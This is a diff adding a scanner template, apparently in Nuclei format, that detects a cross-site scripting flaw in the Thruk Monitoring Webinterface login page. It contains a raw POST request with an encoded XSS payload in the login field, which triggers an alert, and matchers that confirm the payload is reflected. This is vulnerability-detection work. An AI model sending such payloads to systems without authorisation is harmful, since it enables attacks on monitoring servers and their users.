@@ -1,0 +1,42 @@
+id: thruk-xss
+name: Thruk Monitoring Webinterface - Cross-Site Scripting
+author: pikpikcu,ritikchaddha
+severity: high
+description: Thruk Monitoring Webinterface contains a cross-site scripting vulnerability via the login parameter at /thruk/cgi-bin/login.cgi.
+tags:
+- thruk
+- xss
+- vuln
+- nuclei
+references:
+- https://www.thruk.org/download.html
+- https://www.usd.de/en/security-advisory-thruk-monitoring-v2-46-3
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /thruk/cgi-bin/login.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    referer=&login=%22%3Csvg%2Fonload%3Dalert%28document.domain%29%3E%22%40gmail.com&password=test&submit=Login'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <svg/onload=alert(document.domain)>"@gmail.com') called at
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 500
